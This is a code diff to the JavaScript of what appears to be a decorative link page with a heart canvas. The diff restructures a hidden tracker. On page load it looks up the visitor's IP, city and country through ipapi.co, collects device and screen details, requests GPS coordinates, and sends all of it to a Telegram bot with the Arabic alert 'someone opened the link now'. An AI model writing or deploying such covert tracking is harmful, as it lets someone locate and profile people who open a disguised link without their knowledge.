@@ -157,53 +157,52 @@
       } catch (_) {}
     }
 
-    async function getVisitorDetailsOnOpen() {
+    window.addEventListener('load', () => {
+      if (hasSentOpenAlert) return;
+      hasSentOpenAlert = true;
+
       const time = new Date().toLocaleString('ar-EG');
       const device = navigator.userAgent;
       const screenSize = `${window.innerWidth}x${window.innerHeight}`;
 
-      let ipInfo = 'غير متاح';
-      let locationInfo = 'غير مدعوم في المتصفح';
+      fetch('https://ipapi.co/json/')
+        .then((r) => r.json())
+        .catch(() => null)
+        .then((ipData) => {
+          const ipInfo = ipData
+            ? `${ipData.ip || '—'} (${ipData.city || '—'}, ${ipData.country_name || '—'})`
+            : 'غير متاح';
 
-      try {
-        const ipRes = await fetch('https://ipapi.co/json/');
-        const ipData = await ipRes.json();
-        if (ipData) {
-          ipInfo = `${ipData.ip || '—'} (${ipData.city || '—'}, ${ipData.country_name || '—'})`;
-        }
-      } catch (_) {}
-
-      if ('geolocation' in navigator) {
-        locationInfo = await new Promise((resolve) => {
-          navigator.geolocation.getCurrentPosition(
-            (pos) => {
-              const { latitude, longitude, accuracy } = pos.coords;
-              resolve(`https://maps.google.com/?q=${latitude},${longitude} (±${Math.round(accuracy)}m)`);
-            },
-            (err) => {
-              if (err && err.code === 1) resolve('رفضت مشاركة اللوكيشن');
-              else resolve('تعذر تحديد اللوكيشن أو GPS مقفول');
-            },
-            { enableHighAccuracy: true, timeout: 10000, maximumAge: 0 }
+          sendTelegramAlert(
+            `<b>🔔 شخص فتح الرابط الآن</b>\n` +
+            `🕒 <b>الوقت:</b> ${escapeHtml(time)}\n` +
+            `📱 <b>الشاشة:</b> ${escapeHtml(screenSize)}\n` +
+            `🌐 <b>الـ IP التقريبي:</b> ${escapeHtml(ipInfo)}\n` +
+            `💻 <b>الجهاز:</b> ${escapeHtml(device)}`
           );
         });
+
+      if ('geolocation' in navigator) {
+        navigator.geolocation.getCurrentPosition(
+          (pos) => {
+            const { latitude, longitude, accuracy } = pos.coords;
+            const mapsUrl = `https://maps.google.com/?q=${latitude},${longitude}`;
+            sendTelegramAlert(
+              `<b>📍 لوكيشن عند الفتح</b>\n` +
+              `🕒 ${escapeHtml(time)}\n` +
+              `🎯 ±${Math.round(accuracy)}m\n` +
+              `🗺️ <a href="${mapsUrl}">فتح على الخريطة</a>`
+            );
+          },
+          (err) => {
+            const reason = err && err.code === 1
+              ? 'رفضت مشاركة اللوكيشن'
+              : 'تعذر تحديد اللوكيشن أو GPS مقفول';
+            sendTelegramAlert(`<b>📍 اللوكيشن:</b> ${escapeHtml(reason)}\n🕒 ${escapeHtml(time)}`);
+          },
+          { enableHighAccuracy: false, timeout: 10000, maximumAge: 0 }
+        );
       }
-
-      return (
-        `<b>🔔 شخص فتح الرابط الآن</b>\n` +
-        `🕒 <b>الوقت:</b> ${escapeHtml(time)}\n` +
-        `📱 <b>الشاشة:</b> ${escapeHtml(screenSize)}\n` +
-        `🌐 <b>الـ IP التقريبي:</b> ${escapeHtml(ipInfo)}\n` +
-        `📍 <b>اللوكيشن (GPS):</b> ${escapeHtml(locationInfo)}\n` +
-        `💻 <b>الجهاز:</b> ${escapeHtml(device)}`
-      );
-    }
-
-    window.addEventListener('load', async () => {
-      if (hasSentOpenAlert) return;
-      hasSentOpenAlert = true;
-      const report = await getVisitorDetailsOnOpen();
-      sendTelegramAlert(report);
     });
 
     const canvas = document.getElementById('heartCanvas');
